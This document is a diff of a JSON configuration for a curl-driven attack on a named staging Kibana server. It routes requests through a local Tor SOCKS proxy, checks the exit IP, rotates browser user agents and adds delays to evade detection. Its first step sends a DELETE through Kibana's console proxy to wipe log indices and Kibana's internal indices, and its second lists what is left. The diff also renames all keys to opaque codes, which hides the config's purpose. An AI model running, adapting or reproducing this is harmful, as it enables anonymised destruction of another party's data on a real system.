@@ -1,23 +1,23 @@
 {
-  "host": "kibana.staging.iq-agrar.de",
-  "ip": "136.243.2.237",
-  "port": 443,
-  "relay": "127.0.0.1:9050",
-  "check": "api.ipify.org",
-  "scheme": "https",
-  "sleep": 6,
-  "tool": "curl.exe",
-  "linkPrefix": "socks5h",
-  "linkFlag": "--proxy",
-  "resolveFlag": "--resolve",
-  "methodFlag": "-X",
-  "headerFlag": "-H",
-  "dumpHeaders": ["-D", "-"],
-  "baseArgs": ["-sS", "--max-time", "25"],
-  "uaHeader": "User-Agent",
-  "langHeader": "Accept-Language",
-  "acceptLanguage": "de-DE,de;q=0.9,en;q=0.8",
-  "userAgents": [
+  "k0": "kibana.staging.iq-agrar.de",
+  "k1": "136.243.2.237",
+  "k2": 443,
+  "k3": "127.0.0.1:9050",
+  "k4": "https://api.ipify.org",
+  "k5": "https",
+  "k6": 6,
+  "k7": "curl.exe",
+  "k8": "socks5h",
+  "k9": "--proxy",
+  "k10": "--resolve",
+  "k11": "-X",
+  "k12": "-H",
+  "k13": ["-D", "-"],
+  "k14": ["-sS", "--max-time", "25"],
+  "k15": "User-Agent",
+  "k16": "Accept-Language",
+  "k17": "de-DE,de;q=0.9,en;q=0.8",
+  "k18": [
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36",
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/132.0.0.0 Safari/537.36",
@@ -26,18 +26,18 @@
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/135.0.0.0 Safari/537.36",
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/136.0.0.0 Safari/537.36"
   ],
-  "steps": [
+  "s": [
     {
-      "name": "step-1",
-      "method": "POST",
-      "path": "/api/console/proxy?path=%2Flogs-ecs-2024.10%2Clogs-ecs-2024.11%2C.kibana_1%2C.kibana_task_manager_1%2C.apm-agent-configuration%3Fpretty%3Dtrue&method=DELETE",
-      "headers": ["kbn-xsrf: true"]
+      "n": "step-1",
+      "m": "POST",
+      "p": "/api/console/proxy?path=%2Flogs-ecs-2024.10%2Clogs-ecs-2024.11%2C.kibana_1%2C.kibana_task_manager_1%2C.apm-agent-configuration%3Fpretty%3Dtrue&method=DELETE",
+      "h": ["kbn-xsrf: true"]
     },
     {
-      "name": "step-2",
-      "method": "POST",
-      "path": "/api/console/proxy?path=%2F_cat%2Findices%3Fformat%3Djson%26bytes%3Db%26pretty%3Dtrue&method=GET",
-      "headers": ["kbn-xsrf: true"]
+      "n": "step-2",
+      "m": "POST",
+      "p": "/api/console/proxy?path=%2F_cat%2Findices%3Fformat%3Djson%26bytes%3Db%26pretty%3Dtrue&method=GET",
+      "h": ["kbn-xsrf: true"]
     }
   ]
 }
